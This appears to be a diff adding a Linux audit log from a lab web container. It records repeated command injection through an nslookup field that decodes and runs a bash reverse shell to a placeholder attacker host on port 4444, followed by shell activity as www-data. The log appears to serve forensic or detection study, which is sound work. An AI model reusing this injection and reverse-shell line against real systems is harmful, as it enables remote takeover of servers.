@@ -1,0 +1,120 @@
+----
+type=PROCTITLE msg=audit(11/28/2026 17:44:48.710:384) : proctitle=sh -c nslookup  www.nsa.gov;echo <BASE64 of 'bash -i >& /dev/tcp/<PREVIOUS_ATTACKER_IP>/4444 0>&1'> | base64 -d | bash 
+type=PATH msg=audit(11/28/2026 17:44:48.710:384) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:44:48.710:384) : item=1 name=/bin/sh inode=943930 dev=00:36 mode=link,777 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:44:48.710:384) : item=0 name=/bin/sh inode=943863 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 17:44:48.710:384) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 17:44:48.710:384) : argc=3 a0=sh a1=-c a2=nslookup  www.nsa.gov;echo <BASE64 of 'bash -i >& /dev/tcp/<PREVIOUS_ATTACKER_IP>/4444 0>&1'> | base64 -d | bash 
+type=SYSCALL msg=audit(11/28/2026 17:44:48.710:384) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x7fbef5c53cdb a1=0x7fff3ce5a990 a2=0x7fff3ce5f758 a3=0x7fbef6966a50 items=3 ppid=2383 pid=48009 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=sh exe=/bin/dash subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 17:44:48.726:385) : proctitle=bash 
+type=PATH msg=audit(11/28/2026 17:44:48.726:385) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:44:48.726:385) : item=1 name=/bin/bash inode=943845 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:44:48.726:385) : item=0 name=/bin/bash inode=943845 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 17:44:48.726:385) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 17:44:48.726:385) : argc=1 a0=bash 
+type=SYSCALL msg=audit(11/28/2026 17:44:48.726:385) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x55d954a72570 a1=0x55d954a724c0 a2=0x55d954a724d0 a3=0x7fd01890da10 items=3 ppid=48009 pid=48012 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=bash exe=/bin/bash subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 17:44:48.726:386) : proctitle=base64 -d 
+type=PATH msg=audit(11/28/2026 17:44:48.726:386) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:44:48.726:386) : item=1 name=/usr/bin/base64 inode=945095 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:44:48.726:386) : item=0 name=/usr/bin/base64 inode=945095 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 17:44:48.726:386) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 17:44:48.726:386) : argc=2 a0=base64 a1=-d 
+type=SYSCALL msg=audit(11/28/2026 17:44:48.726:386) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x55d954a72590 a1=0x55d954a724d8 a2=0x55d954a724f0 a3=0x7fd01890da10 items=3 ppid=48009 pid=48011 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=base64 exe=/usr/bin/base64 subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 17:46:10.941:387) : proctitle=sh -c nslookup  www.nsa.gov;echo <BASE64 of 'bash -i >& /dev/tcp/<ATTACKER_IP>/4444 0>&1'> | base64 -d | bash 
+type=PATH msg=audit(11/28/2026 17:46:10.941:387) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:46:10.941:387) : item=1 name=/bin/sh inode=943930 dev=00:36 mode=link,777 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:46:10.941:387) : item=0 name=/bin/sh inode=943863 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 17:46:10.941:387) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 17:46:10.941:387) : argc=3 a0=sh a1=-c a2=nslookup  www.nsa.gov;echo <BASE64 of 'bash -i >& /dev/tcp/<ATTACKER_IP>/4444 0>&1'> | base64 -d | bash 
+type=SYSCALL msg=audit(11/28/2026 17:46:10.941:387) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x7fbef5c53cdb a1=0x7fff3ce5a990 a2=0x7fff3ce5f758 a3=0x7fbef6966a50 items=3 ppid=2387 pid=48287 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=sh exe=/bin/dash subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 17:46:10.941:388) : proctitle=bash 
+type=PATH msg=audit(11/28/2026 17:46:10.941:388) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:46:10.941:388) : item=1 name=/bin/bash inode=943845 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:46:10.941:388) : item=0 name=/bin/bash inode=943845 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 17:46:10.941:388) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 17:46:10.941:388) : argc=1 a0=bash 
+type=SYSCALL msg=audit(11/28/2026 17:46:10.941:388) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x55d1822c4570 a1=0x55d1822c44c0 a2=0x55d1822c44d0 a3=0x7fab0bc9ca10 items=3 ppid=48287 pid=48290 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=bash exe=/bin/bash subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 17:46:10.941:389) : proctitle=base64 -d 
+type=PATH msg=audit(11/28/2026 17:46:10.941:389) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:46:10.941:389) : item=1 name=/usr/bin/base64 inode=945095 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:46:10.941:389) : item=0 name=/usr/bin/base64 inode=945095 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 17:46:10.941:389) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 17:46:10.941:389) : argc=2 a0=base64 a1=-d 
+type=SYSCALL msg=audit(11/28/2026 17:46:10.941:389) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x55d1822c4590 a1=0x55d1822c44d8 a2=0x55d1822c44f0 a3=0x7fab0bc9ca10 items=3 ppid=48287 pid=48289 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=base64 exe=/usr/bin/base64 subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 17:46:10.945:390) : proctitle=bash -i 
+type=PATH msg=audit(11/28/2026 17:46:10.945:390) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:46:10.945:390) : item=1 name=/bin/bash inode=943845 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:46:10.945:390) : item=0 name=/bin/bash inode=943845 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 17:46:10.945:390) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 17:46:10.945:390) : argc=2 a0=bash a1=-i 
+type=SYSCALL msg=audit(11/28/2026 17:46:10.945:390) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x308317c8 a1=0x308319c8 a2=0x30830c08 a3=0x7ffd5993a060 items=3 ppid=48290 pid=48291 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=bash exe=/bin/bash subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 17:46:10.957:391) : proctitle=groups 
+type=PATH msg=audit(11/28/2026 17:46:10.957:391) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:46:10.957:391) : item=1 name=/usr/bin/groups inode=945184 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 17:46:10.957:391) : item=0 name=/usr/bin/groups inode=945184 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 17:46:10.957:391) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 17:46:10.957:391) : argc=1 a0=groups 
+type=SYSCALL msg=audit(11/28/2026 17:46:10.957:391) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x36d57ea8 a1=0x36d57fa8 a2=0x36d53e08 a3=0x7fff036f4420 items=3 ppid=48292 pid=48293 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=groups exe=/usr/bin/groups subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 18:29:11.087:431) : proctitle=/bin/true 
+type=PATH msg=audit(11/28/2026 18:29:11.087:431) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=412708 dev=08:01 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:29:11.087:431) : item=1 name=/bin/true inode=393262 dev=08:01 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:29:11.087:431) : item=0 name=/bin/true inode=393262 dev=08:01 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 18:29:11.087:431) : cwd=/home/webadmin 
+type=EXECVE msg=audit(11/28/2026 18:29:11.087:431) : argc=1 a0=/bin/true 
+type=SYSCALL msg=audit(11/28/2026 18:29:11.087:431) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x5642b5f04428 a1=0x5642b5f00680 a2=0x5642b5f0e9e0 a3=0x0 items=3 ppid=56777 pid=56778 auid=webadmin uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=pts1 ses=3 comm=true exe=/usr/bin/true subj=unconfined key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 18:29:15.916:438) : proctitle=/bin/true 
+type=PATH msg=audit(11/28/2026 18:29:15.916:438) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=412708 dev=08:01 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:29:15.916:438) : item=1 name=/bin/true inode=393262 dev=08:01 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:29:15.916:438) : item=0 name=/bin/true inode=393262 dev=08:01 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 18:29:15.916:438) : cwd=/home/webadmin 
+type=EXECVE msg=audit(11/28/2026 18:29:15.916:438) : argc=1 a0=/bin/true 
+type=SYSCALL msg=audit(11/28/2026 18:29:15.916:438) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x557b732979c8 a1=0x557b73294680 a2=0x557b732a2110 a3=0x0 items=3 ppid=56797 pid=56798 auid=webadmin uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=pts1 ses=3 comm=true exe=/usr/bin/true subj=unconfined key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 18:32:58.529:450) : proctitle=sh -c nslookup  www.nsa.gov;echo <BASE64 of 'bash -i >& /dev/tcp/<ATTACKER_IP>/4444 0>&1'> | base64 -d | bash 
+type=PATH msg=audit(11/28/2026 18:32:58.529:450) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:32:58.529:450) : item=1 name=/bin/sh inode=943930 dev=00:36 mode=link,777 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:32:58.529:450) : item=0 name=/bin/sh inode=943863 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 18:32:58.529:450) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 18:32:58.529:450) : argc=3 a0=sh a1=-c a2=nslookup  www.nsa.gov;echo <BASE64 of 'bash -i >& /dev/tcp/<ATTACKER_IP>/4444 0>&1'> | base64 -d | bash 
+type=SYSCALL msg=audit(11/28/2026 18:32:58.529:450) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x7fbef5c53cdb a1=0x7fff3ce5a990 a2=0x7fff3ce5f758 a3=0x7fbef6966a50 items=3 ppid=2382 pid=57551 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=sh exe=/bin/dash subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 18:32:58.529:451) : proctitle=base64 -d 
+type=PATH msg=audit(11/28/2026 18:32:58.529:451) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:32:58.529:451) : item=1 name=/usr/bin/base64 inode=945095 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:32:58.529:451) : item=0 name=/usr/bin/base64 inode=945095 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 18:32:58.529:451) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 18:32:58.529:451) : argc=2 a0=base64 a1=-d 
+type=SYSCALL msg=audit(11/28/2026 18:32:58.529:451) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x563dfd880590 a1=0x563dfd8804d8 a2=0x563dfd8804f0 a3=0x7fbc2c812a10 items=3 ppid=57551 pid=57553 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=base64 exe=/usr/bin/base64 subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 18:32:58.529:452) : proctitle=bash 
+type=PATH msg=audit(11/28/2026 18:32:58.529:452) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:32:58.529:452) : item=1 name=/bin/bash inode=943845 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:32:58.529:452) : item=0 name=/bin/bash inode=943845 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 18:32:58.529:452) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 18:32:58.529:452) : argc=1 a0=bash 
+type=SYSCALL msg=audit(11/28/2026 18:32:58.529:452) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x563dfd880570 a1=0x563dfd8804c0 a2=0x563dfd8804d0 a3=0x7fbc2c812a10 items=3 ppid=57551 pid=57554 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=bash exe=/bin/bash subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 18:32:58.533:453) : proctitle=bash -i 
+type=PATH msg=audit(11/28/2026 18:32:58.533:453) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:32:58.533:453) : item=1 name=/bin/bash inode=943845 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:32:58.533:453) : item=0 name=/bin/bash inode=943845 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 18:32:58.533:453) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 18:32:58.533:453) : argc=2 a0=bash a1=-i 
+type=SYSCALL msg=audit(11/28/2026 18:32:58.533:453) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x55a47c8 a1=0x55a49c8 a2=0x55a3c08 a3=0x7ffee12a0c30 items=3 ppid=57554 pid=57555 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=bash exe=/bin/bash subj=docker-default key=lab_web_exec 
+----
+type=PROCTITLE msg=audit(11/28/2026 18:32:58.537:454) : proctitle=groups 
+type=PATH msg=audit(11/28/2026 18:32:58.537:454) : item=2 name=/lib64/ld-linux-x86-64.so.2 inode=944738 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:32:58.537:454) : item=1 name=/usr/bin/groups inode=945184 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/28/2026 18:32:58.537:454) : item=0 name=/usr/bin/groups inode=945184 dev=00:36 mode=file,755 ouid=root ogid=root rdev=00:00 nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/28/2026 18:32:58.537:454) : cwd=/app 
+type=EXECVE msg=audit(11/28/2026 18:32:58.537:454) : argc=1 a0=groups 
+type=SYSCALL msg=audit(11/28/2026 18:32:58.537:454) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x3d1ceea8 a1=0x3d1cefa8 a2=0x3d1cae08 a3=0x7fffc2161a10 items=3 ppid=57556 pid=57557 auid=unset uid=www-data gid=www-data euid=www-data suid=www-data fsuid=www-data egid=www-data sgid=www-data fsgid=www-data tty=(none) ses=unset comm=groups exe=/usr/bin/groups subj=docker-default key=lab_web_exec
